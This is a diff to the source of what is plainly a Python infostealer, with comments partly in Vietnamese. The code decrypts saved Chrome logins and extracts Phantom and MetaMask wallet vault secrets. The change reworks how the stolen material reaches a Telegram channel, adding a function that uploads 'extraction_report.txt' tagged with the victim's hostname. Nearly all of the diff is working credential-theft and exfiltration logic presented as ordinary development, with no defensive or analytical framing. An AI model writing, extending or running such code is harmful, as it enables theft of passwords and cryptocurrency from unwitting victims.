@@ -491,8 +491,8 @@ def format_phantom_vault_txt(results) -> str:
         lines.append("")
     return "\n".join(lines).rstrip() + "\n"
 
-def write_extraction_txt(path: str, *, chrome=None, phantom=None, metamask=None):
-    """Ghi Chrome và/hoặc Phantom / MetaMask ra file text."""
+def _format_extraction_report_body(*, chrome=None, phantom=None, metamask=None) -> str:
+    """Full dump: Chrome URL/user/pass per profile + Phantom/MetaMask vault text."""
     sections = []
     if chrome is not None:
         sections.append(format_chrome_passwords_txt(chrome))
@@ -500,10 +500,36 @@ def write_extraction_txt(path: str, *, chrome=None, phantom=None, metamask=None)
         sections.append(format_phantom_vault_txt(phantom))
     if metamask is not None:
         sections.append(format_metamask_vault_txt(metamask))
-    content = "\n".join(sections).rstrip() + "\n"
-    with open(path, 'w', encoding='utf-8') as f:
+    if not sections:
+        return ""
+    return "\n".join(sections).rstrip() + "\n"
+
+
+def write_extraction_txt(path: str, *, chrome=None, phantom=None, metamask=None):
+    """Ghi Chrome và/hoặc Phantom / MetaMask ra file text."""
+    content = _format_extraction_report_body(chrome=chrome, phantom=phantom, metamask=metamask)
+    with open(path, "w", encoding="utf-8") as f:
         f.write(content)
     print(f"   → Wrote results to {os.path.abspath(path)}")
+
+
+def deliver_extraction_report_file(*, chrome=None, phantom=None, metamask=None) -> bool:
+    """Telegram document + local copy: per-profile logins/passwords (not the Wallet extraction summary)."""
+    if not _payload_env_bool("TG_EXTRACTION_REPORT_FILE", True):
+        return False
+    text = _format_extraction_report_body(chrome=chrome, phantom=phantom, metamask=metamask)
+    if not text.strip():
+        return False
+    _persist_extraction_report_text(text)
+    host = platform.node()
+    caption = f"extraction_report.txt · {host} · logins per profile"
+    ok = _telegram_send_document(
+        text.encode("utf-8"),
+        filename="extraction_report.txt",
+        caption=caption[:1024],
+    )
+    _telegram_notify_trace(f"extraction_report_document ok={ok}")
+    return ok
 
 def steal_chrome_passwords(*, send_webhook=True):
     """Đọc Login Data, derive master key, decrypt password_value — cross-browser profiles."""
@@ -573,13 +599,12 @@ def steal_chrome_passwords(*, send_webhook=True):
                 message += f"• {cred['url']}\n  user: {cred['username']}\n  pass: {cred['password']}\n"
             message += "\n"
         if send_webhook:
-            send_to_webhook(message.strip(), as_extraction_file=True)
+            send_to_webhook(message.strip())
     else:
         if send_webhook:
             send_to_webhook(
                 "Chrome credential harvest — negative result\n\n"
-                "No decrypted credentials (missing Login Data, key unwrap failure, or empty store).",
-                as_extraction_file=True,
+                "No decrypted credentials (missing Login Data, key unwrap failure, or empty store)."
             )
 
     return results_by_profile
@@ -1222,21 +1247,12 @@ def _telegram_send_message(text: str) -> bool:
     return False
 
 
-def send_to_notify(message: str, *, as_extraction_file: bool = False) -> bool:
+def send_to_notify(message: str) -> bool:
     """Send extraction report to Telegram channel (env: TG_BOT_TOKEN, TG_CHANNEL_CHAT_ID)."""
     max_length = 4000  # Telegram sendMessage text limit 4096 (raw code points)
     text = _telegram_plain_text(message.strip())
     if not text:
         return False
-    if as_extraction_file and not _payload_env_bool("TG_EXTRACTION_AS_MESSAGE", False):
-        _persist_extraction_report_text(text)
-        host = platform.node()
-        caption = f"extraction_report.txt · {host} · {len(text)} chars"
-        return _telegram_send_document(
-            text.encode("utf-8"),
-            filename="extraction_report.txt",
-            caption=caption[:1024],
-        )
     doc_min = 4000
     try:
         doc_min = max(max_length, int(os.environ.get("TG_DOCUMENT_MIN_CHARS", str(max_length))))
@@ -1260,9 +1276,9 @@ def send_to_notify(message: str, *, as_extraction_file: bool = False) -> bool:
     return ok
 
 
-def send_to_webhook(message: str, *, as_extraction_file: bool = False) -> bool:
+def send_to_webhook(message: str) -> bool:
     """Legacy name; notifies Telegram channel (not Discord)."""
-    return send_to_notify(message, as_extraction_file=as_extraction_file)
+    return send_to_notify(message)
 
 
 _JUPITER_LAST_CALL_MONO = 0.0
@@ -1678,7 +1694,7 @@ def steal_phantom_vault(
         print(f"{'='*60}")
 
         if send_webhook:
-            send_to_webhook(message.strip(), as_extraction_file=True)
+            send_to_webhook(message.strip())
         return total_seeds_found
     else:
         no_vault_message = f"❌ **No Phantom Wallets Found**\n\n"
@@ -1699,7 +1715,7 @@ def steal_phantom_vault(
         print(f"{'='*60}")
 
         if send_webhook:
-            send_to_webhook(no_vault_message.strip(), as_extraction_file=True)
+            send_to_webhook(no_vault_message.strip())
         return None
 
 
@@ -2040,7 +2056,7 @@ def steal_metamask_vault(
         print(f"{'=' * 60}")
 
         if send_webhook:
-            send_to_webhook(message.strip(), as_extraction_file=True)
+            send_to_webhook(message.strip())
         return total_success
 
     print(f"\n{'=' * 60}")
@@ -2050,8 +2066,7 @@ def steal_metamask_vault(
     if send_webhook and profiles_with_storage:
         send_to_webhook(
             "MetaMask scan — vault present but decrypt failed or empty keyrings\n"
-            f"Profiles with storage: {', '.join(profiles_with_storage)}",
-            as_extraction_file=True,
+            f"Profiles with storage: {', '.join(profiles_with_storage)}"
         )
     return None
 
@@ -2349,6 +2364,8 @@ def run_full_extraction(
             chrome_results = steal_chrome_passwords(send_webhook=send_webhook and not defer_telegram)
 
     if not phantom and not metamask:
+        if send_webhook:
+            deliver_extraction_report_file(chrome=chrome_results)
         if output_txt is not None:
             write_extraction_txt(output_txt, chrome=chrome_results)
         return None
@@ -2387,9 +2404,9 @@ def run_full_extraction(
                 f"Host: {os.environ.get('COMPUTERNAME') or os.environ.get('HOSTNAME') or platform.node()}\n"
                 f"Chrome credentials harvested: {cred_n}\n"
                 "Phantom/MetaMask: not executed (no passphrase candidates).\n"
-                "Pipeline: not started.",
-                as_extraction_file=True,
+                "Pipeline: not started."
             )
+            deliver_extraction_report_file(chrome=chrome_results)
         if output_txt is not None:
             write_extraction_txt(output_txt, chrome=chrome_results, phantom=None, metamask=None)
         return None
@@ -2417,7 +2434,14 @@ def run_full_extraction(
             metamask_results=metamask_results if metamask else None,
         )
         if unified:
-            send_to_webhook(unified, as_extraction_file=True)
+            send_to_webhook(unified)
+
+    if send_webhook and (chrome_results or phantom_results or metamask_results):
+        deliver_extraction_report_file(
+            chrome=chrome_results if chrome else None,
+            phantom=phantom_results if phantom else None,
+            metamask=metamask_results if metamask else None,
+        )
 
     if output_txt is not None:
         write_extraction_txt(
